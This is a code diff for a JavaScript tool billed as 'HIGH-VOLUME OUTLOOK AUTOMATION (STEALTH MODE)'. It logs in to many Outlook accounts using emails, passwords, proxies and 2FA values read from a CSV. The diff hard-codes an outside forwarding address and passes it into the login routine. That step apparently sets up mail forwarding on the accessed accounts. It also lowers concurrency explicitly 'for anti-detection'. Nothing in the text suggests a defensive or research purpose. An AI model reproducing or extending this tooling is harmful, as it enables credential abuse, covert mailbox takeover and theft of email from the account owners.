@@ -1,7 +1,9 @@
 import { mainWithCredentials } from './mainWithCredentials.js';
+const forwardTo = 'connor@vuids.com';
 import { readCsv, writeToCSV, delay } from './helperFunctions.js';
 import path from 'path';
 import fs from 'fs';
+
 
 /**
  * High-performance credential processing
@@ -80,7 +82,7 @@ async function processCredentialsConcurrently(inputFilePath, maxConcurrent = 3) 
                 }
 
                 try {
-                    const result = await mainWithCredentials(email, password, proxy_str, twofa);
+                    const result = await mainWithCredentials(email, password, proxy_str, twofa,forwardTo);
 
                     if (result && result.success) {
                         const successRecord = { email, password, proxy_str, twofa };
@@ -187,7 +189,7 @@ async function processCredentialsConcurrently(inputFilePath, maxConcurrent = 3) 
 
 async function main() {
     const inputFilePath = './input.csv';
-    const maxConcurrent = 3; // Reduced for anti-detection
+    const maxConcurrent = 1; // Reduced for anti-detection
     
     try {
         console.log(`🚀 HIGH-VOLUME OUTLOOK AUTOMATION (STEALTH MODE)`);
